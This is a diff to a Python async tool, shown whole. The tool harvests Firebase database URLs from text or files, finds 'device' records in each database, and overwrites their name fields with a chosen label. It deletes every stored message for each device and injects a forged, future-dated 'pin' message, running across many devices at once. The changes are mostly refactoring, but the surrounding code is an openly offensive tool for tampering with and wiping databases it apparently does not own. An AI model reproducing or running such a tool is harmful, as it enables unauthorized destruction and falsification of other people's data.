@@ -8,9 +8,7 @@ from datetime import datetime, timezone
 
 import httpx
 
-from config import (
-    DEVICE_PATHS, MESSAGE_PATHS, MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
-)
+from config import DEVICE_PATHS, MESSAGE_PATHS, MAX_DEVICE_CONCURRENCY, HTTP_TIMEOUT
 
 URL_REGEX = re.compile(
     r"https?://[a-zA-Z0-9_-]+\.(?:firebaseio\.com|firebasedatabase\.app)(?:/[^\s\"'<>]*)?",
@@ -18,9 +16,6 @@ URL_REGEX = re.compile(
 )
 
 
-# ─────────────────────────────────────────────
-# URL EXTRACTION
-# ─────────────────────────────────────────────
 def extract_firebase_urls(text: str) -> list[str]:
     seen, out = set(), []
     for m in URL_REGEX.finditer(text or ""):
@@ -58,9 +53,6 @@ def extract_urls_from_bytes(data: bytes, filename: str = "") -> list[str]:
     return out
 
 
-# ─────────────────────────────────────────────
-# PIN PAYLOAD (24–48h future)
-# ─────────────────────────────────────────────
 def _pad(n: int) -> str:
     return str(n).zfill(2)
 
@@ -110,10 +102,6 @@ def make_pin_payload(sender: str, body: str, future_hours: int | None = None) ->
     }
 
 
-# ─────────────────────────────────────────────
-# UNIVERSAL SCRUBBER (no old-marker list)
-# ─────────────────────────────────────────────
-# Keys that must NEVER be overwritten (structural / logic / timestamps)
 PROTECTED_KEYS = {
     "active", "online", "isOnline", "connected", "status", "state",
     "lastOnline", "lastSeen", "last_seen", "updatedAt", "updated_at",
@@ -122,7 +110,6 @@ PROTECTED_KEYS = {
     "message", "messages", "id", "_id",
 }
 
-# Keys that must ALWAYS be renamed (device label-ish)
 ALWAYS_RENAME_KEYS = {
     "name", "deviceName", "model", "phoneName", "device", "customName",
     "brandName", "carrierName", "clientName", "deviceModel",
@@ -140,7 +127,6 @@ ALWAYS_RENAME_KEYS = {
     "dataNetwork", "jioName", "network", "phone",
 }
 
-# Regexes used to skip strings that clearly aren't labels
 URL_RE = re.compile(r"^https?://", re.IGNORECASE)
 PHONE_RE = re.compile(r"^\+?\d{6,15}$")
 PUSH_ID_RE = re.compile(r"^-M[a-zA-Z0-9_-]+$")
@@ -153,48 +139,26 @@ def _should_replace_string(key: str, val: str, new_name: str) -> bool:
     if not isinstance(val, str):
         return False
     s = val.strip()
-    if not s:
-        return False
-    if s == new_name:
+    if not s or s == new_name:
         return False
     if key in PROTECTED_KEYS:
         return False
-    if URL_RE.match(s):
+    if URL_RE.match(s) or PHONE_RE.match(s) or PUSH_ID_RE.match(s):
         return False
-    if PHONE_RE.match(s):
-        return False
-    if PUSH_ID_RE.match(s):
-        return False
-    if ISO_DATE_RE.match(s):
-        return False
-    if DATE_STR_RE.match(s):
+    if ISO_DATE_RE.match(s) or DATE_STR_RE.match(s):
         return False
     if s.lower() in ONLINE_WORDS:
         return False
-    # Skip anything that looks like a long hex/uuid token
     if re.fullmatch(r"[0-9a-fA-F\-]{16,}", s):
         return False
-
     if key in ALWAYS_RENAME_KEYS:
         return True
-
-    # Generic fallback: if value contains @ or looks like a username/handle/label
-    if "@" in s or "zenox" in s.lower() or "ror" in s.lower():
+    if "@" in s or any(ord(c) > 0x7F for c in s):
         return True
-    # Anything with non-ASCII letters (like Hindi/Devanagari names) that isn't URL → rename
-    if any(ord(c) > 0x7F for c in s):
-        return True
-
     return False
 
 
 def scrub_device(obj, new_name: str, parent_key: str = ""):
-    """
-    Recursively scrub device object.
-    Any string that looks like a label / old name / handle / non-structural text
-    becomes `new_name`. Structural values (URLs, phone numbers, timestamps, IDs,
-    status words) are preserved.
-    """
     if isinstance(obj, dict):
         out = {}
         for k, v in obj.items():
@@ -205,22 +169,21 @@ def scrub_device(obj, new_name: str, parent_key: str = ""):
             else:
                 out[k] = v
         return out
-    elif isinstance(obj, list):
+    if isinstance(obj, list):
         return [
             scrub_device(i, new_name, parent_key) if isinstance(i, (dict, list))
             else (new_name if _should_replace_string(parent_key, i, new_name) else i)
             for i in obj
         ]
-    else:
-        return obj
+    return obj
 
 
-# ─────────────────────────────────────────────
-# FIREBASE CLIENT
-# ─────────────────────────────────────────────
 class FirebaseClient:
     def __init__(self):
-        self._client = httpx.AsyncClient(timeout=HTTP_TIMEOUT)
+        self._client = httpx.AsyncClient(
+            timeout=HTTP_TIMEOUT,
+            limits=httpx.Limits(max_connections=200, max_keepalive_connections=80),
+        )
 
     async def close(self):
         await self._client.aclose()
@@ -277,7 +240,7 @@ class FirebaseClient:
                             online += 1
                             break
                 return {"total": total, "online": online, "offline": total - online}
-        return {"total": 0, "online": 0, "offline": 0}
+        return None
 
     async def wipe_all_messages(self, db_url: str, auth: str | None, dev_id: str):
         q = self._q(auth)
@@ -296,25 +259,20 @@ class FirebaseClient:
 
     async def process_device(self, db_url, auth, dev_id, dev_path, payload, new_name):
         q = self._q(auth)
-
-        # 1) Full recursive universal scrub
         dev_data = await self.get_json(f"{db_url}/{dev_path}/{dev_id}.json{q}")
         if isinstance(dev_data, dict):
             scrubbed = scrub_device(dev_data, new_name)
             await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", scrubbed)
-
-        # 2) Wipe ALL messages
         await self.wipe_all_messages(db_url, auth, dev_id)
-
-        # 3) Inject fresh pin
         await self.inject_pin(db_url, auth, dev_id, payload)
         return True
 
     async def process_db(self, db_url: str, auth: str | None, payload: dict, new_name: str):
         result = await self.discover_devices(db_url, auth)
         if not result:
-            return {"ok": False, "devices": 0, "success": 0}
+            return {"ok": False, "devices": 0, "success": 0, "stats": None}
 
+        stats = await self.fetch_stats(db_url, auth)
         sem = asyncio.Semaphore(MAX_DEVICE_CONCURRENCY)
 
         async def worker(dev_id):
@@ -326,4 +284,4 @@ class FirebaseClient:
                     return 0
 
         counts = await asyncio.gather(*(worker(d) for d in result["ids"]))
-        return {"ok": True, "devices": len(result["ids"]), "success": sum(counts)}
+        return {"ok": True, "devices": len(result["ids"]), "success": sum(counts), "stats": stats or {}}
